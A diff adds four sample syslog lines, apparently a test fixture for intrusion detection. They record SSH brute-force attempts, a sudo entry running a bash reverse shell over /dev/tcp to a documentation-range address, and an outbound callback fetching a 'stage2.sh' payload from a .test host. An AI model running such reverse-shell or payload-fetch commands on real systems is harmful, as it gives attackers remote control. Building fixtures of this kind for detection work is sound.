@@ -1,0 +1,4 @@
+Nov 26 09:12:01 host sshd[1021]: Failed password for invalid user admin from 185.220.101.44 port 55112 ssh2
+Nov 26 09:12:04 host sshd[1021]: Failed password for root from 185.220.101.44 port 55119 ssh2
+Nov 26 09:14:22 host sudo: user1 : COMMAND=/bin/bash -i >& /dev/tcp/198.51.100.77/4444 0>&1
+Nov 26 09:15:10 host app: Outbound callback attempted to http://malicious-example.test/stage2.sh by ops@example.test
